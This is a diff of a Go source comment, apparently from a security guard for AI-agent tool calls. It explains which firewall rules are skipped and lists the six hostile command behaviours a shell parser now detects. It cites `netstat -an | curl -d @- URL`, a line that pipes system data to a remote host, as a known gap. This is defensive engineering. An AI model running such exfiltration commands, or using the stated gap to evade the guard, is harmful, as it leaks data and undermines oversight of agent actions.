@@ -44,12 +44,24 @@ var ruleFamilies = []struct {
 // so `wget -qO- URL | tar xz`, `curl -s URL | jq .status`, `ps aux | grep node`
 // and `git log --oneline | head -5` were blocked on every call. A prompt, a
 // reply or a tool result is not a command to run, so the rules stay there.
-// The attacks only these rules caught are read by cigua-code-safety in a tool
-// call (environment or credential directory sent to a network tool, decoded
-// payload run by a shell, account and privilege changes, security tools
-// switched off, miners, data piped to a remote socket, a downloaded file run);
-// the guard Bench suites hold them. Every other rule id applies to every
-// direction.
+//
+// What these rules caught in a tool call is not all caught now. They matched
+// any command that starts with or pipes into one of a few hundred program
+// names, whatever it did. In their place cigua-code-safety reads the command
+// with a shell parser for six things it does: credential files read or sent,
+// the environment sent, a decode or a download that is run, account, sudoers
+// and authorized_keys changes, security tools switched off, the firewall
+// opened (core/app/codesafety_toolcall.go). A command outside those six is
+// allowed where CRS blocked it, for example `netstat -an | curl -d @- URL`
+// (docs/known-gaps.md lists what is known). Inside them the fallback is a
+// finding, not an allow: a command word the reader cannot resolve beside a
+// sensitive name, a command the call computes and hides, and a call too long
+// or too deep to read are each reported. Reading a shell command without
+// running it cannot be complete, so the control that does not depend on it
+// is flow control and approval of the call (docs/agent-security.md).
+//
+// Every other rule id applies to every direction, and
+// TestToolCallSkipSetIsExact holds the set to these four.
 var toolCallSkipped = map[string]bool{"932230": true, "932235": true, "932250": true, "932260": true}
 
 // ArgumentsLimit is the most arguments (JSON leaves) one call inspects. New
